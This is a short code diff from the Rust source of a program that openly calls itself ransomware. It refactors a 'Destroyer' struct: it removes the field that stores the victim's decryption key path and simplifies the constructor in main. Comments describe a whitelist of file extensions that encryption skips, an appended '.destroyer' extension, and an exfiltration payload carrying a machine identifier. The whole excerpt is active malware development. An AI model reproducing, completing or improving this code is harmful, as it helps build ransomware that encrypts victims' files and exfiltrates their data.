@@ -70,7 +70,6 @@ impl Counter {
 struct Destroyer {
     public_key: &'static str,
     white_list_extensions: Vec<String>, // extension that the program will skip in encryption
-    encrypted_key_path: String, // path where we store the victim key to decrypt
     gen_file_extension: String, // the generated file extension after encrypting example : (encrypted_file.extension)
     exfil_payload: ExfilPayload,
     counter: Counter,
@@ -80,13 +79,11 @@ struct Destroyer {
 impl Destroyer {
     fn new(
         public_key: &'static str,
-        encrypted_key_path: String,
         gen_file_extension: String,
     ) -> Destroyer {
         Destroyer {
             public_key,
             white_list_extensions: pkg::white_list(),
-            encrypted_key_path,
             gen_file_extension,
             exfil_payload: ExfilPayload {
                 machine_identifier: pkg::random_hex(32),
@@ -198,12 +195,6 @@ fn main() {
     unsafe {
         std::env::set_var("WGPU_BACKEND", "dx12");
     }
-
-    let mut ransomeware = Destroyer::new(
-        rsa_public_key(),
-        "test".to_string(),
-        ".destroyer".to_string(),
-    );
-
+    let mut ransomeware = Destroyer::new(rsa_public_key(),".destroyer".to_string());
     ransomeware.run();
 }
